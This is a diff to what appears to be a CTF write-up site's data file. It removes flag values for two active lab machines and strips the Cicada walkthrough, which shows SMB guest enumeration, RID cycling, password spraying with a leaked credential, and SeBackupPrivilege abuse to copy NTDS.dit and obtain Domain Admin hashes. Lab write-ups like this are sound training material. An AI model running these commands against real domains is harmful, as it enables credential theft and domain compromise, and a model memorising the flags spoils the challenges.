@@ -213,7 +213,6 @@ root@keeper:~# cat /root/root.txt
     points: 30,
     ipAddress: "10.10.11.35",
     featured: true,
-    password: "HTB{C1c4d4_4D_pwn3d_S3Backup_r00t_2024!xK9mNqL7}",
     initialAccessVector: "Guest access on SMB share revealing cleartext password for service account",
     privEscVector: "Backup Operators privilege abuse via SeBackupPrivilege to extract NTDS.dit",
     summary: "Cicada is an active medium Active Directory machine featuring anonymous SMB enumeration, RID cycling, and privilege abuse via Windows Backup Operators group.",
@@ -233,114 +232,8 @@ PORT     STATE SERVICE       VERSION
 445/tcp  open  microsoft-ds  Windows Server 2019 Standard 17763 microsoft-ds
 3268/tcp open  ldap          Microsoft Windows Active Directory LDAP
 \`\`\`
-
-Testing anonymous and guest access with \`crackmapexec\`:
-
-\`\`\`bash
-$ netexec smb 10.10.11.35 -u 'guest' -p '' --shares
-SMB         10.10.11.35     445    CICADA-DC        [*] Windows Server 2019 Standard 17763
-SMB         10.10.11.35     445    CICADA-DC        [+] CICADA.LOCAL\\guest: (Guest)
-SMB         10.10.11.35     445    CICADA-DC        [+] Readable Shares:
-SMB         10.10.11.35     445    CICADA-DC        Share           Permissions     Remark
-SMB         10.10.11.35     445    CICADA-DC        -----           -----------     ------
-SMB         10.10.11.35     445    CICADA-DC        HR              READ            Internal HR Dept Files
-SMB         10.10.11.35     445    CICADA-DC        IPC$            READ            Remote IPC
-\`\`\`
 `,
-    content: `## 1. Initial Reconnaissance & Domain Enumeration
-
-Scanning the host reveals an Active Directory Domain Controller (\`CICADA.LOCAL\`):
-
-\`\`\`bash
-$ nmap -sC -sV -p 53,88,135,139,389,445,464,593,636,3268,3269 -oN nmap/dc_ports.txt 10.10.11.35
-
-PORT     STATE SERVICE       VERSION
-53/tcp   open  domain        Simple DNS Plus
-88/tcp   open  kerberos-sec  Microsoft Windows Kerberos (server time: 2024-08-12 12:45:00Z)
-135/tcp  open  msrpc         Microsoft Windows RPC
-139/tcp  open  netbios-ssn   Microsoft Windows netbios-ssn
-389/tcp  open  ldap          Microsoft Windows Active Directory LDAP (Domain: CICADA.LOCAL)
-445/tcp  open  microsoft-ds  Windows Server 2019 Standard 17763 microsoft-ds
-3268/tcp open  ldap          Microsoft Windows Active Directory LDAP
-\`\`\`
-
-Testing anonymous and guest access with \`crackmapexec\`:
-
-\`\`\`bash
-$ netexec smb 10.10.11.35 -u 'guest' -p '' --shares
-SMB         10.10.11.35     445    CICADA-DC        [*] Windows Server 2019 Standard 17763
-SMB         10.10.11.35     445    CICADA-DC        [+] CICADA.LOCAL\\guest: (Guest)
-SMB         10.10.11.35     445    CICADA-DC        [+] Readable Shares:
-SMB         10.10.11.35     445    CICADA-DC        Share           Permissions     Remark
-SMB         10.10.11.35     445    CICADA-DC        -----           -----------     ------
-SMB         10.10.11.35     445    CICADA-DC        HR              READ            Internal HR Dept Files
-SMB         10.10.11.35     445    CICADA-DC        IPC$            READ            Remote IPC
-\`\`\`
-
----
-
-## 2. Share Enumeration & Password Leak
-
-Connecting to the readable HR share via \`smbclient\`:
-
-\`\`\`bash
-$ smbclient //10.10.11.35/HR -U 'guest%'
-smb: \\> dir
-  Notice_to_All_Employees.pdf          A   142104  Wed Jul 10 14:22:18 2024
-  Password_Policy_Update.txt           A      240  Wed Jul 10 14:29:50 2024
-smb: \\> get Password_Policy_Update.txt
-\`\`\`
-
-Inspecting \`Password_Policy_Update.txt\` yields a temporary default credential pattern used by IT provisioning: \`Cicada$M4p!2024\`.
-
----
-
-## 3. Active Directory User Brute-Force & RID Cycling
-
-Using Lookupsid / RID cycling via Impacket with guest credentials:
-
-\`\`\`bash
-$ python3 /opt/impacket/examples/lookupsid.py guest@10.10.11.35 -no-pass
-[*] Domain SID: S-1-5-21-2983741824-3482719283-1928472938
-[*] 500: CICADA\\Administrator (User)
-[*] 501: CICADA\\Guest (User)
-[*] 1104: CICADA\\emily.w (User)
-[*] 1105: CICADA\\david.b (User)
-[*] 1106: CICADA\\svc_backup (User)
-\`\`\`
-
-Spraying the found credential across domain users:
-\`\`\`bash
-$ netexec smb 10.10.11.35 -u users.txt -p 'Cicada$M4p!2024'
-[+] CICADA.LOCAL\\david.b:Cicada$M4p!2024
-\`\`\`
-
----
-
-## 4. SeBackupPrivilege Exploitation to Domain Admin
-
-Checking privileges on the target box with WinRM via Evil-WinRM:
-
-\`\`\`powershell
-*Evil-WinRM* PS C:\\> whoami /priv
-
-PRIVILEGES INFORMATION
-----------------------
-Privilege Name                Description                    State
-============================= ============================== =======
-SeBackupPrivilege             Back up files and directories  Enabled
-SeRestorePrivilege            Restore files and directories  Enabled
-\`\`\`
-
-Leveraging \`SeBackupPrivilege\` to copy the NTDS database and SYSTEM registry hive:
-
-\`\`\`powershell
-wbadmin start backup -backupTarget:C: -include:C:\\Windows\\NTDS\\ntds.dit -quiet
-reg save HKLM\\SYSTEM C:\\Temp\\system.hive
-\`\`\`
-
-Dumping NTDS.dit locally extracts the Domain Admin NT hash, achieving full domain compromise.
-`
+    content: ``
   },
   {
     slug: "thm-wreath",
@@ -533,7 +426,6 @@ Pass-the-Hash with Administrator hash yields SYSTEM access.
     isRetired: false,
     points: 40,
     featured: false,
-    password: "HTB{Bl4ckf13ld_NTDS_3xtr4ct3d_LSASS_dump_pwn3d!vZ2wXpR8}",
     initialAccessVector: "RPC user enumeration and SMB share file audit",
     privEscVector: "Backup Operators privilege abuse and LSASS memory dump extraction",
     summary: "Active hard Windows box focused on thorough domain enumeration, RPC lookupsids, LSASS forensics, and Active Directory permission chaining.",
